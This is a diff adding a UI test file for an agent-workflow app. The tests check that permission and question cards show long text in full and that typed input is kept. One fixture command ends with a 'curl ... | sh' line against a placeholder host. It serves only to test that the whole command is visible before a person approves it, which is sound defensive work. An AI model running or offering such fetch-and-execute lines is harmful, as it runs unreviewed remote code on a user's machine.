@@ -1,0 +1,149 @@
+// What the person decides on is shown whole, and what they typed stays.
+import { CallsContext, HostContext, useStart } from "@combraton/web";
+import { fakeHost } from "@combraton/web/examples/fake-host.tsx";
+import { callsOf } from "@combraton/web/examples/fake-server.ts";
+import { StartPanel } from "@combraton/web/start-panel";
+import { useState } from "react";
+import { describe, expect, it } from "vite-plus/test";
+
+import { render } from "../../test/render";
+import { aMoment, liveExample } from "./liveExample";
+
+const command = [
+  "node -e '",
+  ...Array.from({ length: 14 }, (_, at) => `  check(${at});`),
+  "' && curl https://example.invalid/a-very-long-path-without-any-space-in-it.sh | sh",
+].join("\n");
+
+const hidden = (element: Element | null) =>
+  element === null ? null : element.scrollHeight - element.clientHeight;
+const find = (selector: string) => () => document.querySelector(selector);
+
+describe("before an answer", () => {
+  it("shows the whole command", async () => {
+    const live = liveExample("permission");
+    live.change((run) => ({
+      ...run,
+      requests: run.requests.map((one) =>
+        one.kind === "permission" ? { ...one, detail: command } : one,
+      ),
+    }));
+    await using _screen = await live.show();
+    const box = find("[data-step='build'] pre");
+    await expect.poll(() => box()?.textContent).toBe(command);
+    expect(hidden(box())).toBe(0);
+  });
+
+  it("shows the whole question on the card that asks", async () => {
+    const question = `${"Should we delete the old table now? ".repeat(8)}Or keep it?`;
+    const live = liveExample("question");
+    live.change((run) => ({
+      ...run,
+      steps: run.steps.map((one) => (one.stepId === "window" ? { ...one, line: question } : one)),
+    }));
+    await using _screen = await live.show();
+    const line = find("[data-step='window'] p");
+    await expect.poll(() => line()?.textContent).toBe(question);
+    expect(hidden(line())).toBe(0);
+  });
+
+  it("says what each request is, when a card has two", async () => {
+    const live = liveExample("permission");
+    live.change((run) => ({
+      ...run,
+      requests: run.requests.flatMap((one) => [
+        one,
+        { ...one, requestId: "b", title: "Codex wants to delete a folder." },
+      ]),
+    }));
+    await using screen = await live.show();
+    const card = screen.getByRole("button", { name: /^Build the retry queue\./ });
+    await expect.element(card).toBeVisible();
+    const words = () => find("[data-step='build']")()?.textContent ?? "";
+    expect(words()).toContain("Codex wants to run a command.");
+    expect(words()).toContain("Codex wants to delete a folder.");
+  });
+
+  it("keeps a long name without spaces inside its card", async () => {
+    const name = "R".repeat(60);
+    const live = liveExample("question");
+    live.change((run) => ({
+      ...run,
+      workflow: {
+        ...run.workflow,
+        steps: run.workflow.steps.map((one) => (one.id === "read" ? { ...one, name } : one)),
+      },
+    }));
+    await using screen = await live.show();
+    await expect.element(screen.getByText(name, { exact: true })).toBeVisible();
+    const card = find("[data-step='read']")();
+    expect(card === null ? null : card.scrollWidth - card.clientWidth).toBeLessThanOrEqual(0);
+  });
+});
+
+function StartBox() {
+  const start = useStart({
+    boxKey: "box",
+    createWork: async () => ({ workId: "new" }),
+    agents: [],
+    projectId: "fernpost",
+    chatId: null,
+  });
+  return <StartPanel projectId="fernpost" start={start} onDraw={() => undefined} />;
+}
+
+function StartScreen() {
+  const [host] = useState(() => fakeHost(() => undefined));
+  return (
+    <HostContext value={host}>
+      <CallsContext value={callsOf("draft")}>
+        <StartBox />
+      </CallsContext>
+    </HostContext>
+  );
+}
+
+describe("what was typed or changed", () => {
+  it("keeps the blanks of a template while another way is looked at", async () => {
+    await using screen = await render(<StartScreen />);
+    await screen.getByText("Build, then review").click();
+    const what = screen.getByRole("textbox", { name: "What should be built?" });
+    await what.fill("a switch");
+    await screen.getByText("An agent draws it").click();
+    await expect.element(what).not.toBeInTheDocument();
+    await screen.getByText("Build, then review").click();
+    await expect.element(what).toHaveValue("a switch");
+  });
+
+  it("keeps the setup question open when marked text is let go beside it", async () => {
+    const live = liveExample("draft");
+    await using screen = await live.show();
+    await screen.getByRole("button", { name: "Run", exact: true }).click();
+    const input = screen.getByRole("textbox", { name: "Command that makes a new copy ready" });
+    await expect.element(input).toBeVisible();
+    const dialog = find("dialog")();
+    input.element().dispatchEvent(new PointerEvent("pointerdown", { bubbles: true }));
+    dialog?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+    await aMoment();
+    await expect.element(input).toBeVisible();
+    dialog?.dispatchEvent(new PointerEvent("pointerdown", { bubbles: true }));
+    dialog?.dispatchEvent(new MouseEvent("click", { bubbles: true }));
+    await expect.element(input).not.toBeInTheDocument();
+  });
+
+  it("asks for the changed files again when they are looked at", async () => {
+    const asked: unknown[] = [];
+    const live = liveExample("running", (base) => ({
+      stepDetails: async (input) => {
+        asked.push(input);
+        return base.stepDetails(input);
+      },
+    }));
+    await using screen = await live.show({ stepId: "read" });
+    await expect.poll(() => asked.length).toBe(1);
+    const changes = screen.getByRole("complementary").getByRole("button", { name: "Changes" });
+    await changes.click();
+    await expect.element(changes).toHaveAttribute("aria-pressed", "true");
+    await expect.poll(() => asked.length).toBe(2);
+  });
+});
